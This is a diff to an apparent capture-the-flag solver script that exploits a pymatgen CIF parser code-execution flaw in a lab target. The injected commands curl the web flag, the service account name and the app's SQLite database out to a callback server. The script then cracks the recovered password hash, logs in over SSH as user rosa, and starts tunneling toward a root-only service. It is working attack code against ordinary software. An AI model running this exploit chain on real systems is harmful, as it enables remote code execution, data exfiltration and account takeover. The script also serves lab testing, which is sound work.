@@ -19,10 +19,14 @@ TARGET = os.environ.get("TARGET_URL", "http://chemistry-target:5000")
 TARGET_HOST = os.environ.get("TARGET_HOST", "chemistry-target")
 EXPECTED_WEB = os.environ["EXPECTED_WEB_FLAG"]
 EXPECTED_USER = os.environ["EXPECTED_USER_FLAG"]
-EXPECTED_ROOT = os.environ["EXPECTED_ROOT_FLAG"]
+EXPECTED_ROOT = os.environ.get("EXPECTED_ROOT_FLAG", "")
+CHALLENGE_STAGE = os.environ.get("CHALLENGE_STAGE", "root").lower()
+if CHALLENGE_STAGE not in {"web", "user", "root"}:
+    raise SystemExit("CHALLENGE_STAGE must be web, user or root")
 CALLBACK_PORT = 8001
 DB_CAPTURE = pathlib.Path("/tmp/chemistry-live.db")
 WEB_CAPTURE = pathlib.Path("/tmp/chemistry-web-flag.txt")
+IDENTITY_CAPTURE = pathlib.Path("/tmp/chemistry-app-identity.txt")
 
 
 class Callback(http.server.BaseHTTPRequestHandler):
@@ -33,6 +37,8 @@ class Callback(http.server.BaseHTTPRequestHandler):
             WEB_CAPTURE.write_bytes(payload)
         elif self.path == "/db":
             DB_CAPTURE.write_bytes(payload)
+        elif self.path == "/identity":
+            IDENTITY_CAPTURE.write_bytes(payload)
         else:
             self.send_error(404)
             return
@@ -81,12 +87,18 @@ def main():
     # The malicious CIF reaches pymatgen's actual vulnerable transformation parser
     # only when the saved structure is viewed, matching the upstream behavior.
     callback_ip = socket.gethostbyname(socket.gethostname())
-    callback_command = (
+    callback_parts = [
         "curl -fsS --max-time 10 -X POST --data-binary @/home/app/web.txt "
-        f"http://{callback_ip}:8001/webflag && "
-        "curl -fsS --max-time 10 -X POST --data-binary @$(ls /home/app/instance/*.db) "
-        f"http://{callback_ip}:8001/db"
-    )
+        f"http://{callback_ip}:8001/webflag",
+        "curl -fsS --max-time 10 -X POST --data-binary \"$(id -un)\" "
+        f"http://{callback_ip}:8001/identity",
+    ]
+    if CHALLENGE_STAGE != "web":
+        callback_parts.append(
+            "curl -fsS --max-time 10 -X POST --data-binary @$(ls /home/app/instance/*.db) "
+            f"http://{callback_ip}:8001/db"
+        )
+    callback_command = " && ".join(callback_parts)
     cif = """data_5yOhtAoR
 _audit_creation_date 2018-06-08
 _audit_creation_method "Pymatgen CIF Parser Arbitrary Code Execution Exploit"
@@ -111,12 +123,19 @@ _space_group_magn.name_BNS  "P  n'  m  a'  "
     assert match, "Malicious CIF was not stored in the normal structure workflow"
     session.get(TARGET + "/structure/" + match.group(1), timeout=20)
     for _ in range(40):
-        if DB_CAPTURE.exists() and DB_CAPTURE.stat().st_size > 0 and WEB_CAPTURE.exists():
+        has_db = DB_CAPTURE.exists() and DB_CAPTURE.stat().st_size > 0
+        if WEB_CAPTURE.exists() and IDENTITY_CAPTURE.exists() and (CHALLENGE_STAGE == "web" or has_db):
             break
         time.sleep(0.5)
-    assert DB_CAPTURE.exists() and DB_CAPTURE.stat().st_size > 0, "No database callback from the real pymatgen parser RCE"
     assert WEB_CAPTURE.exists() and WEB_CAPTURE.read_text().strip() == EXPECTED_WEB, "CIF parser RCE did not retrieve the exact app-level Web Flag"
-    print("PASS: real CIF parser RCE retrieved the exact app-level Web Flag", flush=True)
+    assert IDENTITY_CAPTURE.exists() and IDENTITY_CAPTURE.read_text().strip() == "app", "CIF parser RCE did not execute as the app service account"
+    print("PASS: real CIF parser RCE retrieved the exact app-level Web Flag and confirmed app identity", flush=True)
+    if CHALLENGE_STAGE == "web":
+        server.shutdown()
+        print("PASS: Web Challenge stops after its own Flag on a fresh target", flush=True)
+        return
+
+    assert DB_CAPTURE.exists() and DB_CAPTURE.stat().st_size > 0, "No database callback from the real pymatgen parser RCE"
 
     # Recover the live SQLite hash and perform an offline dictionary check.
     import sqlite3
@@ -129,6 +148,11 @@ _space_group_magn.name_BNS  "P  n'  m  a'  "
 
     user = run(["sshpass", "-p", recovered] + ssh_base() + ["-o", "PreferredAuthentications=password", "-o", "PubkeyAuthentication=no", f"rosa@{TARGET_HOST}", "cat /home/rosa/user.txt"], timeout=20)
     assert user.stdout.strip() == EXPECTED_USER, "SSH rosa did not return the exact User Flag"
+    print("PASS: independent CIF-to-SSH player chain retrieved the exact User Flag", flush=True)
+    if CHALLENGE_STAGE == "user":
+        server.shutdown()
+        print("PASS: User Challenge stops after its own Flag on a fresh target", flush=True)
+        return
 
     # Reach the root-owned loopback-only aiohttp site through a real SSH local forward.
     tunnel = subprocess.Popen(
